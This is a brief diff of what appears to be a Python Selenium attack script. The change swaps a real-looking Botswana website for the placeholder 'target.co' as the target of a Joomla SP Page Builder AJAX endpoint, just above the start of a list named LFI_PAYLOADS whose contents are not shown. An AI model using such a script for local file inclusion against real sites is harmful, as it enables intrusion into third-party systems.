@@ -10,8 +10,8 @@ from selenium.webdriver.chrome.options import Options
 from selenium.webdriver.chrome.service import Service
 
 # --- Configuration ---
-TARGET_URL = "https://bec.co.bw/index.php?option=com_sppagebuilder&view=ajax&format=json&callback=addon"
-BASE_URL = "https://bec.co.bw"
+TARGET_URL = "https://target.co/index.php?option=com_sppagebuilder&view=ajax&format=json&callback=addon"
+BASE_URL = "https://target.co"
 
 # --- Payloads ---
 LFI_PAYLOADS = [
